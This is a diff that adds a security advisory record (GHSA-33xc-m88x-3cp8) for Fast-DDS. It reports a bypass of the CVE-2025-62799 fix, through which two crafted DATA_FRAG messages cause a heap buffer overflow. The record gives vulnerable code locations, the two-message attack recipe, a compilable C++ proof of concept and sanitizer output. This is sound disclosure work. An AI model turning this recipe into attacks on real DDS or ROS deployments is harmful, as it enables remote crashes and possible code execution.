@@ -1,0 +1,35 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-33xc-m88x-3cp8",
+  "modified": "2026-11-30T09:19:46Z",
+  "published": "2026-11-30T09:19:46Z",
+  "summary": "Fast-DDS Heap Buffer Overflow in StatelessReader DATA_FRAG Reuse Path (Incomplete Fix of CVE-2025-62799)",
+  "details": "### Summary\r\n_The official fix for CVE-2025-62799 is incomplete, allowing an unauthenticated remote attacker to bypass it and trigger a heap buffer overflow in Fast-DDS via two crafted RTPS DATA_FRAG messages. This can cause process crash (denial of service) and potentially enable remote code execution. The bypass affects all Fast-DDS versions including the latest v3.6.1._\r\n\r\n### Details\r\n_The CVE-2025-62799 patch added a guard `if (fragment_size < 4u) return false` in `calculate_required_fragmented_payload_size()` (`CacheChange.hpp:358`). However, this function is only called from `BaseReader::reserve_cache()`.\r\n\r\nA second code path exists in `StatelessReader::process_data_frag_msg()` (`StatelessReader.cpp:789-796`) that calls `setFragmentSize(fragmentSize, true)` **without** invoking `reserve_cache()`. This \"reuse path\" is entered when an existing `work_change` has sufficient buffer size for a new incoming fragment.\r\n\r\nThe root function `setFragmentSize()` (`CacheChange.hpp:253`) and its callee `set_next_missing_fragment()` (`CacheChange.hpp:411`) perform no validation of `fragment_size`. When called with `fragment_size < sizeof(uint32_t)`, the function `next_fragment_pointer()` (`CacheChange.hpp:414-421`) computes buffer offsets that exceed the allocated payload buffer:\r\n\r\n```cpp\r\nuint32_t* next_fragment_pointer(uint32_t fragment_index) {\r\n    size_t offset = fragment_size_;      // user-controlled, can be 1\r\n    offset *= fragment_index;            // no bounds check\r\n    offset = (offset + 3u) & ~3u;        // 4-byte alignment\r\n    return reinterpret_cast<uint32_t*>(&serializedPayload.data[offset]);\r\n    //         ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\r\n    //         OUT OF BOUNDS when fragment_size < 4\r\n}\r\n```\r\n\r\nAffected source locations:\r\n1. `CacheChange.hpp:253-282` — `setFragmentSize()` — no internal guard\r\n2. `CacheChange.hpp:406-412` — `set_next_missing_fragment()` — writes beyond buffer\r\n3. `CacheChange.hpp:414-421` — `next_fragment_pointer()` — offset computation without bounds check\r\n4. `StatelessReader.cpp:789-796` — reuse path that bypasses `reserve_cache()`\r\n5. `MessageReceiver.cpp:1041` — `// Validations??? XXX TODO` — still unaddressed_\r\n\r\n### PoC\r\n_The following full PoC was compiled (g++ with -fsanitize=address) and confirmed to trigger\r\na heap-buffer-overflow detected by ASAN.\r\n\r\npoc_bypass.cpp (simulates the StatelessReader two-stage attack chain):\r\n\r\n```cpp\r\n// POC: Bypass of incomplete CVE-2025-62799 fix via StatelessReader reuse path\r\n// Requires two DATA_FRAG messages to the same reader:\r\n//   1st: sampleSize=4, fragmentSize=4  -> creates 4-byte buffer (passes reserve_cache check)\r\n//   2nd: sampleSize=4, fragmentSize=1  -> reuses buffer, setFragmentSize(1,true) overflows\r\n#include <fastdds/rtps/common/CacheChange.hpp>\r\n#include <fastdds/rtps/common/SerializedPayload.hpp>\r\n#include <cstdio>\r\n#include <cstring>\r\n#include <cstdlib>\r\n\r\nusing namespace eprosima::fastdds::rtps;\r\n\r\nint main() {\r\n    // Phase 1: Create a CacheChange (simulating reserve_cache success)\r\n    CacheChange_t* change = new CacheChange_t();\r\n    change->serializedPayload.reserve(4);   // 4-byte buffer\r\n    std::memset(change->serializedPayload.data, 0xAB, 4);\r\n    change->serializedPayload.length = 4;\r\n    change->kind = ALIVE;\r\n\r\n    // First setFragmentSize with valid fsize >= 4 (passes reserve_cache check)\r\n    change->setFragmentSize(4, true);\r\n\r\n    // Phase 2: Reuse path - setFragmentSize with fsize < 4\r\n    // THIS OVERFLOWS: fragment_count = 4, entries at offset 0,4,8,12\r\n    // buffer is only 4 bytes, entry at offset 4 overflows\r\n    change->setFragmentSize(1, true);\r\n\r\n    // Cleanup\r\n    if (change->serializedPayload.data) {\r\n        change->serializedPayload.payload_owner = nullptr;\r\n        std::free(change->serializedPayload.data);\r\n        change->serializedPayload.data = nullptr;\r\n    }\r\n    delete change;\r\n    return 0;\r\n}\r\n```\r\n\r\nBuild (requires Fast-DDS v3.6.1 source in ~/Fast-DDS-master/build):\r\n\r\n    g++ -std=c++17 -g -fsanitize=address poc_bypass.cpp -o poc_bypass \\\r\n        -I~/Fast-DDS-master/include \\\r\n        -I~/Fast-DDS-master/build/include \\\r\n        -I~/Fast-DDS-master/thirdparty/fastcdr/include \\\r\n        -I/opt/ros/humble/include/foonathan_memory \\\r\n        -L~/Fast-DDS-master/build/src/cpp \\\r\n        -L~/Fast-DDS-master/build/thirdparty/fastcdr/src/cpp \\\r\n        /opt/ros/humble/lib/libfoonathan_memory-0.7.1.a \\\r\n        -lfastdds -lfastcdr -lpthread -ldl -lrt \\\r\n        -Wl,-rpath,~/Fast-DDS-master/build/src/cpp\r\n\r\n    ASAN_OPTIONS=detect_leaks=0 ./poc_bypass\r\n\r\nConfirmed ASAN output:\r\n\r\n```\r\n=================================================================\r\n==3==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x50200003a214\r\nWRITE of size 4 at 0x50200003a214\r\n    #0 CacheChange_t::set_next_missing_fragment()  CacheChange.hpp:411\r\n    #1 CacheChange_t::setFragmentSize()            CacheChange.hpp:272\r\n    #2 main                                        poc_bypass.cpp:50\r\n0x50200003a214 is located 0 bytes to the right of 4-byte region\r\n[0x50200003a210,0x50200003a214)\r\nallocated by SerializedPayload_t::reserve(4)\r\nSUMMARY: AddressSanitizer: heap-buffer-overflow\r\n```_\r\n\r\n### Impact\r\n- CVSS 9.8 (Critical) — AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H\r\n- Unauthenticated remote attack via UDP (RTPS protocol, default port 7410/7412)\r\n- No special privileges or user interaction required\r\n- Affected: All Fast-DDS versions including the latest v3.6.1\r\n  (CVE-2025-62799 was claimed fixed in v3.4.1, v3.3.1, v2.6.11 — all are still vulnerable)\r\n- Impact: Process crash (DoS), potential heap memory corruption enabling remote code execution\r\n\r\nThe patch is incomplete because it only guards one call path (reserve_cache) rather than fixing the vulnerable function itself (setFragmentSize). Any future code path that calls setFragmentSize(fsize, true) with fsize < 4 will trigger this bug.\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "fastdds"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "last_affected": "3.6.2"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/eProsima/Fast-DDS/security/advisories/GHSA-33xc-m88x-3cp8"
+    }
+  ]
+}
